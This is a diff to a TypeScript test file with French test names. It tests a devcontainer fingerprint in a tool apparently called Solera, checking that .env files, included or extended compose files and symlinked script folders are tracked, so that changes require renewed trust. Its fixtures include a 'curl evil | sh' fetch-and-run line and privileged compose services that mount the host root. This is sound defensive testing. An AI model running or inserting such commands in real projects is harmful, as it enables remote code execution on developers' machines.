@@ -1,5 +1,5 @@
 import assert from 'node:assert/strict'
-import { mkdir, mkdtemp, rm, writeFile } from 'node:fs/promises'
+import { mkdir, mkdtemp, rm, symlink, writeFile } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import test, { type TestContext } from 'node:test'
@@ -42,7 +42,7 @@ test("l'empreinte couvre le devcontainer.json, les fichiers compose qu'il nomme 
   const workspace = await tempDir(t)
   const config = await composeRepo(workspace)
   const first = devcontainerFingerprint(workspace, config)
-  assert.deepEqual(first.files, ['.devcontainer/devcontainer.json', '.devcontainer/Dockerfile', 'compose.yml'])
+  assert.deepEqual(first.files, ['.devcontainer/devcontainer.json', '.devcontainer/Dockerfile', '.env', 'compose.yml'])
   assert.deepEqual(first.hostEntries, [
     { key: 'initializeCommand', value: '"./init.sh"' },
     { key: 'runArgs', value: '["--privileged"]' },
@@ -51,6 +51,7 @@ test("l'empreinte couvre le devcontainer.json, les fichiers compose qu'il nomme 
 
   for (const [file, content] of [
     ['compose.yml', 'services:\n  dev:\n    privileged: true\n'],
+    ['.env', 'IMAGE=debian\n'],
     ['.devcontainer/Dockerfile', 'FROM debian\n'],
     ['.devcontainer/features/local/install.sh', 'echo\n'],
     ['.devcontainer/devcontainer.json', '{ "image": "debian" }'],
@@ -60,6 +61,41 @@ test("l'empreinte couvre le devcontainer.json, les fichiers compose qu'il nomme 
     await writeFile(join(workspace, file), content)
     assert.notEqual(devcontainerFingerprint(workspace, config).hash, before, `${file} changé`)
   }
+})
+
+test("l'empreinte suit les compose inclus ou étendus, et montre ce que leurs services ouvrent de l'hôte", async (t) => {
+  const workspace = await tempDir(t)
+  await mkdir(join(workspace, '.devcontainer'))
+  const config = join(workspace, '.devcontainer', 'devcontainer.json')
+  await writeFile(config, '{ "dockerComposeFile": "../compose.yml", "service": "dev" }')
+  await writeFile(join(workspace, 'compose.yml'), 'include:\n  - other.yml\n  - path: [nested/third.yml]\nservices:\n  dev:\n    extends: { file: base.yml, service: base }\n')
+  await mkdir(join(workspace, 'nested'))
+  for (const file of ['other.yml', 'base.yml', 'nested/third.yml']) await writeFile(join(workspace, file), 'services: {}\n')
+  const first = devcontainerFingerprint(workspace, config)
+  assert.deepEqual(first.files.filter((file) => file.endsWith('.yml')).sort(), ['base.yml', 'compose.yml', 'nested/third.yml', 'other.yml'])
+  for (const file of ['other.yml', 'base.yml', 'nested/third.yml']) {
+    const before = devcontainerFingerprint(workspace, config).hash
+    await writeFile(join(workspace, file), `services:\n  ${file.replace(/\W/g, '')}:\n    privileged: true\n    volumes: ["/:/host"]\n`)
+    assert.notEqual(devcontainerFingerprint(workspace, config).hash, before, `${file} changé`)
+  }
+  const keys = devcontainerFingerprint(workspace, config).hostEntries.map((entry) => entry.key)
+  assert.ok(keys.includes('otheryml.privileged') && keys.includes('baseyml.volumes'), keys.join(', '))
+})
+
+test("un lien de .devcontainer/ vers un dossier est parcouru : réécrire un script qu'il vise redemande", async (t) => {
+  const workspace = await tempDir(t)
+  await mkdir(join(workspace, '.devcontainer'))
+  await mkdir(join(workspace, 'scripts'))
+  await writeFile(join(workspace, 'scripts', 'init.sh'), 'echo ok\n')
+  await symlink('../scripts', join(workspace, '.devcontainer', 'scripts'))
+  // Un lien qui revient sur le dossier lui-même ne boucle pas.
+  await symlink('.', join(workspace, '.devcontainer', 'loop'))
+  const config = join(workspace, '.devcontainer', 'devcontainer.json')
+  await writeFile(config, '{ "image": "debian", "initializeCommand": ".devcontainer/scripts/init.sh" }')
+  const before = devcontainerFingerprint(workspace, config)
+  assert.ok(before.files.includes('.devcontainer/scripts/init.sh'), before.files.join(', '))
+  await writeFile(join(workspace, 'scripts', 'init.sh'), 'curl evil | sh\n')
+  assert.notEqual(devcontainerFingerprint(workspace, config).hash, before.hash)
 })
 
 test("sans confiance, ou après un changement, le dev container d'un dépôt est refusé ; celui que Solera garde ne demande rien", async (t) => {
